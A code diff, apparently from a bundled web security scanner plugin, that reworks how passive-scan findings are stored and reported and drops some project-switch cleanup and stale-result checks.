+          CoverageStore.get().recordFinding(checkID, request.getId(), finding.validationStatus);
           const reqResp = await sdk2.requests.get(finding.correlation.requestID);
-          if (!reqResp || runProjectGeneration !== projectGeneration) return;
+          if (!reqResp) return;
           if (!config.passive.severities.includes(finding.severity)) return;
-          const stored = storedFindingFor(finding, {
+          const stored = {
             id: createPrefixedRandomId("find-"),
+            name: finding.name,
+            description: finding.description,
+            severity: finding.severity,
+            validationStatus: validationStatusFor(finding),
             checkID,
             sessionID: passiveTaskID,
             requestID: finding.correlation.requestID,
             host: reqResp.request.getHost(),
             path: reqResp.request.getPath(),
             detectedAt: Date.now()
-          });
+          };
           const isNew = FindingsStore.get().add(stored);
           if (!isNew) return;
-          if (stored.validationStatus === "confirmed") {
-            void publishConfirmedFinding(sdk2, stored, reqResp.request).catch((error) => {
-              handleAutomaticPublicationError(sdk2, stored, error);
-            });
-          }
+          const wrappedDescription = `Severity: \`${finding.severity.toUpperCase()}\`. Validation: \`${stored.validationStatus}\`. Check: \`${checkID}\`.
+
+${finding.description}`;
+          sdk2.findings.create({
+            reporter: "OffensIA Scanner: Passive",
+            request: reqResp.request,
+            title: finding.name,
+            description: wrappedDescription
+          });
         });
-        const result = await runnable.run([request.getId()]);
-        switch (result.kind) {
+        const result4 = await runnable.run([request.getId()]);
+        switch (result4.kind) {
           case "Finished":
             queueStore.updateTaskStatus(passiveTaskID, "completed");
             break;
           case "Interrupted":
-            queueStore.updateTaskStatus(passiveTaskID, "cancelled", result.reason);
+            queueStore.updateTaskStatus(passiveTaskID, "cancelled", result4.reason);
             break;
           case "Error":
-            queueStore.updateTaskStatus(passiveTaskID, "failed", result.error);
+            queueStore.updateTaskStatus(passiveTaskID, "failed", result4.error);
             break;
         }
       } catch (error) {
@@ -10318,10 +11096,8 @@ async function init(sdk) {
     const projectId = project2?.getId();
     if (projectId === currentProjectId) return;
     currentProjectId = projectId;
-    projectGeneration += 1;
     queueStore.clearTasks();
     passiveDedupeKeys = /* @__PURE__ */ new Map();
-    await queueStore.cancelActiveRunnables("ProjectChanged");
     const runningSessionIds = scannerStore.listRunningSessionIds();
     for (const sessionId of runningSessionIds) {
       const runnable = scannerStore.getRunnable(sessionId);
@@ -10331,8 +11107,6 @@ async function init(sdk) {
     await configStore.switchProject(projectId);
     await scannerStore.switchProject(projectId);
     queueStore.switchProject(projectId);
-    FindingsStore.get().clear();
-    RequestLogStore.get().clear();
   });
 }
 export {
